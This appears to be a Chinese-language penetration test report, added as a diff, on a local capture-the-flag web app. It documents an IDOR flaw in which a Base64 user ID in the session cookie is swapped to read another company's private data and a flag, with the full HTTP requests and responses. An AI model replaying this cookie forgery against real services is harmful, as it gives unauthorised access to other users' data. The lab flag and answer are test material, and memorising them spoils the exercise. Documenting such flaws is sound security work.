@@ -1,0 +1,126 @@
+# IDOR 漏洞渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32804/ |
+| 漏洞类型 | IDOR (Insecure Direct Object Reference via Cookie) |
+| 严重度 | HIGH |
+| Flag | `flag{0d8ca439-1cc2-4de9-a83f-08182aede041}` |
+| 测试时间 | 2026-12-08 01:52 - 01:58 |
+| 执行状态 | 完成 |
+
+本报告记录了对目标 Web 应用的渗透测试全过程。目标应用通过 Cookie 存储经 Base64 编码的用户 ID 作为身份标识，服务器端未校验请求者与资源归属的一致性，导致越权访问漏洞。
+
+## 2. 攻击链分析
+
+### 2.1 应用架构识别
+
+- 服务端框架: uvicorn (FastAPI)
+- 认证方式: Cookie `access_token`，值为 `Bearer {Base64(UserID)}`
+- 数据端点: `/company/{id}/jobs`
+- 登录端点: POST `/token` (form-encoded: username, password)
+- 其他端点: `/edit_profile/{id}`
+
+### 2.2 漏洞原理
+
+应用将用户 ID 以 Base64 编码形式存入 Cookie 作为会话凭证。服务端仅解码 Cookie 获取用户身份，未校验：
+1. Cookie 中的 ID 与请求路径 `/company/{id}/jobs` 中的 ID 是否一致
+2. 请求者是否确实拥有 Cookie 所声称的身份
+
+因此攻击者可通过修改 Cookie 中 Base64 编码的数字值，以任意用户身份访问其数据。
+
+### 2.3 攻击步骤
+
+```
+1. 使用已知凭据 demo/demo 登录 POST /token
+2. 从 303 响应中提取 Set-Cookie: access_token="Bearer MQ=="
+3. Base64 解码 MQ== -> 1，确认 ID 格式为纯整数
+4. 构造目标 ID=2 的 Cookie: base64("2") = Mg==
+5. 携带 Cookie access_token="Bearer Mg==" 请求 /company/2/jobs
+6. 响应 200，包含 company2 私有数据及 flag
+```
+
+## 3. 子任务执行记录
+
+### 3.1 任务 1-1: 基线请求与 Cookie 解析
+
+| 步骤 | 请求 | 响应 | 关键发现 |
+|------|------|------|----------|
+| 1 | GET / | 200 OK (1258 bytes) | 登录页面，无 Set-Cookie |
+| 2 | POST /token (form: username=demo&password=demo, redirect-times=3) | 303 -> GET /company/1/jobs -> 401 | 自动跟随重定向未携带 Cookie |
+| 3 | POST /token (form: username=demo&password=demo, redirect-times=0) | 303 See Other | Set-Cookie: access_token="Bearer MQ=="; HttpOnly; Path=/; SameSite=lax |
+
+**结论**: Cookie 名称 `access_token`，值 `Bearer MQ==`，Base64 解码为整数 `1`。
+
+### 3.2 任务 1-2: IDOR 越权遍历与差分验证
+
+| 步骤 | Cookie | 请求 | 状态码 | Content-Length | 响应内容 |
+|------|--------|------|--------|----------------|----------|
+| 基线 | Bearer MQ== (ID=1) | GET /company/1/jobs | 200 | 956 | "demo Job 1:demo Job 1 Description" |
+| 越权 | Bearer Mg== (ID=2) | GET /company/2/jobs | 200 | 1077 | "company2 Job 1" + "secret:flag{0d8ca439-1cc2-4de9-a83f-08182aede041}" |
+
+**差分对比**:
+- Content-Length 从 956 增至 1077（+121 bytes）
+- 越权响应包含基线中不存在的 `secret:` 前缀条目
+- flag 仅出现在 ID=2 的响应中，排除"flag 对所有用户公开"的可能
+
+### 3.3 任务 1-3: /token 端点方法适配探测（辅助验证）
+
+| 步骤 | 请求体 | 状态码 | 响应 |
+|------|--------|--------|------|
+| 1 | 空 body (Content-Length: 0) | 422 | {"detail":[{"type":"missing","loc":["body","username"],...}]} |
+| 2 | JSON {"id":2} | 422 | {"detail":[{"type":"missing","loc":["body","username"],...}]} |
+
+**结论**: /token 为纯 OAuth2 登录端点，仅接受 form-encoded username/password，不包含额外数据泄露面。
+
+## 4. 完整 HTTP 证据
+
+### 4.1 基线请求 (ID=1)
+
+```http
+GET /company/1/jobs HTTP/1.1
+Host: 127.0.0.1:32804
+Cookie: access_token="Bearer MQ=="
+```
+
+响应关键片段:
+```html
+<h2>Jobs for Company 1</h2>
+<li class="list-group-item"><p>demo Job 1:demo Job 1 Description</p></li>
+```
+
+### 4.2 越权请求 (ID=2)
+
+```http
+GET /company/2/jobs HTTP/1.1
+Host: 127.0.0.1:32804
+Cookie: access_token="Bearer Mg=="
+```
+
+响应关键片段:
+```html
+<h2>Jobs for Company 2</h2>
+<li class="list-group-item"><p>company2 Job 1:company2 Job 1 Description</p></li>
+<li class="list-group-item"><p>secret:flag{0d8ca439-1cc2-4de9-a83f-08182aede041}</p></li>
+```
+
+## 5. 风险落档
+
+已通过 `cybersecurity-risk` 工具落档，记录参数:
+
+| 字段 | 值 |
+|------|-----|
+| target | http://127.0.0.1:32804/company/{id}/jobs |
+| title | Cookie Base64 用户 ID 越权访问 / IDOR via Base64-encoded User ID in Cookie |
+| type | auth-bypass |
+| severity | high |
+| parameter | Cookie: access_token |
+| payload | access_token="Bearer Mg==" |
+| request-file | /home/djx/yakit-projects/temp/http-request-1548927545.txt |
+| response-file | /home/djx/yakit-projects/temp/http-response-848723829.txt |
+
+## 6. 结论
+
+本次渗透测试成功验证了目标应用的 IDOR 漏洞并完成 flag 获取。攻击链路径明确且可复现：利用 Cookie 中 Base64 编码的用户 ID 缺乏服务器端归属校验这一设计缺陷，仅需替换 Cookie 值即可越权访问任意用户数据。漏洞根因为身份载体与会话绑定缺失，属于 OWASP Top 10 A01 (Broken Access Control) 范畴。
